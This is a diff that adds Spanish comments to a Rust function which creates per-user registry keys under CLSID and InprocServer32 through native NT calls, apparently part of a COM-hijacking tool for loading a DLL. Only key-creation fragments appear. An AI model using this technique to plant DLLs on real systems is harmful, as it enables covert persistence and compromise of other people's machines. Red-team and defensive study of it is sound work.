@@ -147,7 +147,7 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
     let _ = rtl_free_self_process_heap(hkcu_path.Buffer as LPVOID);
     let hkcu_handle = hkcu_handle?;
 
-    let clsid_root_str = "Software\\Classes\\CLSID";
+    let clsid_root_str = "Software\\Classes\\CLSID"; //creamos clave root por si acaso no hay nada com
     unicode_string_dyn!(clsid_root_unicode, clsid_root_str);
     let (clsid_root_handle, _) = match nt_create_key(
         &clsid_root_unicode,
@@ -163,7 +163,7 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
     };
     let _ = nt_close(hkcu_handle);
 
-    unicode_string_dyn!(class_id_unicode, candidate.class_id);
+    unicode_string_dyn!(class_id_unicode, candidate.class_id); //creamos clave root + clsid
     let (class_handle, state) = match nt_create_key(
         &class_id_unicode,
         KEY_WRITE | KEY_READ | KEY_WOW64_64KEY,
@@ -183,7 +183,7 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
         return Err("[!] La clave ya existia, este error es raro y no debe de aparecer.".to_string());
     }
 
-    let inproc_str = "InprocServer32";
+    let inproc_str = "InprocServer32"; //creamos clave root + clsid + inprocserver32 - > metemos dll + threadingmodel si hay
     unicode_string_dyn!(inproc_unicode, inproc_str);
     let (inproc_handle, _) = match nt_create_key(
         &inproc_unicode,
